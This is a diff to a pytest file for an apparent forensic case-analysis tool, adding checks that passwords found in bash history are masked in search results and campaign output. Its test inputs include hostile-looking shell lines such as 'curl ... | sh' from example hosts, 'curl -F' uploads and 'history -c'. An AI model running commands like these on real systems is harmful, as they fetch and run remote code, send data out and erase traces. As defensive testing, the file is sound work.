@@ -12,6 +12,7 @@ import pytest
 from fastapi.testclient import TestClient
 from typer.testing import CliRunner
 
+from afa.case_tools import case_find_indicator
 from afa.cli import app
 from afa.correlate import open_case
 from afa.gui import create_app
@@ -270,6 +271,11 @@ class TestLeads:
                                      "scp a u:Hunter2pw@h:/", "curl -F t=Hunter2pw x", "curl https://hooks.example.com/services/Hunter2pw | sh", "/tmp/x Hunter2pw", "Hunter2pw; history -c", "curl https://u:Hunter2pw@example.com/a | sh", "echo '$Hunter2pw' | sudo -S /tmp/x", "/tmp/x /Hunter2pw", "curl https://Hunter2pw/x | sh"])
     def test_no_secret_is_shown(self, tmp_path, cmd):
         h = one(tmp_path, files={"root/.bash_history": cmd + "\n"})
+        assert any("Hunter2pw" in text for _, text, _, _ in h["records"])                         # it is searched whole
+        case = open_case([], linux=[h])                                                           # and shown masked wherever it is found
+        found = case_find_indicator(case, "Hunter2pw")
+        assert found["items"] and "Hunter2pw" not in str(found["items"]) + str(found["by_host"]) + str(case.campaign)
+        h.pop("records")
         assert h["leads"] and "Hunter2pw" not in str(h)
 
     def test_hostile_lines_do_not_stall(self):
@@ -290,7 +296,7 @@ class TestAcrossTheTool:
         assert "DB-02, compromised from" in x["from"][0] and "the Linux host's own clock" in x["from"][0]
         assert case.campaign["pivot_chain"] == plain.campaign["pivot_chain"] and case.campaign["entry_host"] == plain.campaign["entry_host"] and case.campaign["confidence"] == plain.campaign["confidence"]
 
-    def test_questions_report_console_and_command_line(self, tmp_path):
+    def test_questions_report_console_and_command_line(self, tmp_path, monkeypatch):
         p = archive(tmp_path, self.files())
         case = open_case(CASE, linux=load(p))
         a = CaseOfflinePlanner().investigate("What happened on the Linux hosts?", case)
@@ -305,4 +311,6 @@ class TestAcrossTheTool:
         assert out.exit_code == 0 and "app-01" in out.output and "Root can change every one of these files" in out.output
         assert run(app, ["linux", str(tmp_path / "none")]).exit_code == 1 and run(app, ["linux", str(p), "--linux-zone", "Nowhere/X"]).exit_code == 1
         assert run(app, ["case", "--packages", CASE, "--linux", str(p)]).exit_code == 0
-        assert run(app, ["gui", "--linux", str(p)]).exit_code == 1
+        served = []
+        monkeypatch.setattr("afa.gui.serve", lambda evidence, *a, **k: served.append(evidence))
+        assert run(app, ["gui", "--linux", str(p)]).exit_code == 0 and served[0]["linux"]             # Linux servers alone open as a case
